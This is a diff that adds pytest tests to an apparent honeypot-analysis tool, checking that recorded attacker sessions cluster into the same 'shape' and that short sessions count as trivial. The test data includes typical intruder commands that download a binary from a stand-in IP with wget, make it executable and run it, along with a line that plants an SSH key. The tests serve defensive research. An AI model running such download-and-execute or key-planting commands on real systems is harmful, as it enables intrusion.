@@ -63,3 +63,33 @@ def test_two_keys_same_campaign_comment_same_shape():
     a = "echo ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIOMqqnkVzrm0SdG6UOoqKLsabgH5C9 rsa-key"
     b = "echo ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIBc0ZnYz4Wq9a8Lw3HDz6sQmNO rsa-key"
     assert normalise(a) == normalise(b) == "echo ssh-ed25519 <key> rsa-key"
+
+
+def test_session_shape_same_for_same_script():
+    from helpers import make_session
+
+    from honeylab.shapes import session_shape
+
+    a = make_session(["cd /tmp; wget http://198.51.100.20/x", "chmod +x x; ./x"])
+    b = make_session(["cd /tmp; wget http://203.0.113.5/x", "chmod +x x; ./x"])
+    assert session_shape(a) == session_shape(b)
+    assert session_shape(a).digest == session_shape(b).digest
+    assert len(session_shape(a).digest) == 12 and not session_shape(a).trivial
+
+
+@pytest.mark.parametrize(
+    ("commands", "trivial"),
+    [
+        ([], True),
+        (["exit"], True),
+        (["ls", "ls"], True),
+        (["uname -a", "exit"], False),
+        (["cd /tmp; wget <url>; chmod +x x; ./x"], False),  # one line, but long enough
+    ],
+)
+def test_trivial_shapes(commands, trivial):
+    from helpers import make_session
+
+    from honeylab.shapes import session_shape
+
+    assert session_shape(make_session(commands)).trivial is trivial
